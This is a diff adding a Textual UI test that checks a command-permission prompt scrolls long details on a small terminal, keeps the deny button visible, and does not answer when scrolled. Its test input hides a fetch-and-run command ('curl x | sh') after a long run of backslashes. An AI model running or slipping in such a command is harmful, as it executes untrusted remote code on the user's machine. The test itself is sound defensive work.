@@ -166,6 +166,42 @@ class PermissionTextTests(unittest.IsolatedAsyncioTestCase):
                     shown = str(prompt.query_one("#permission-body", Static).render())
                 self.assertIn(repr(text), shown)
 
+    async def test_long_details_scroll_and_leave_the_buttons_on_a_small_terminal(
+        self,
+    ) -> None:
+        from textual.app import App
+        from textual.containers import VerticalScroll
+        from textual.widgets import Button, Static
+
+        from cli.tui.permission import PermissionPrompt
+
+        long = "\\" * 489 + "; curl x | sh\n"
+        for text, (width, height), cut in (
+            (long, (80, 24), True),
+            ("ls", (120, 40), False),
+        ):
+            with self.subTest(cut=cut):
+                app = App()
+                async with app.run_test(size=(width, height)) as pilot:
+                    prompt = PermissionPrompt(
+                        PermissionRequest(
+                            "vm_type", f"vm_type 'text'={text!r}", ["vm_type"]
+                        )
+                    )
+                    chosen: list[object] = []
+                    await app.push_screen(prompt, chosen.append)
+                    await pilot.pause()
+                    details = prompt.query_one("#permission-details", VerticalScroll)
+                    deny = prompt.query_one("#permission-deny", Button)
+                    title = str(prompt.query_one("#permission-title", Static).render())
+                    self.assertLessEqual(deny.region.bottom, height)
+                    self.assertEqual(details.max_scroll_y > 0, cut)
+                    self.assertEqual("up and down scroll" in title, cut)
+                    await pilot.press("end")
+                    await pilot.pause()
+                    self.assertEqual(details.scroll_y, details.max_scroll_y)
+                    self.assertEqual(chosen, [])  # scrolling never answers
+
 
 if __name__ == "__main__":
     unittest.main()
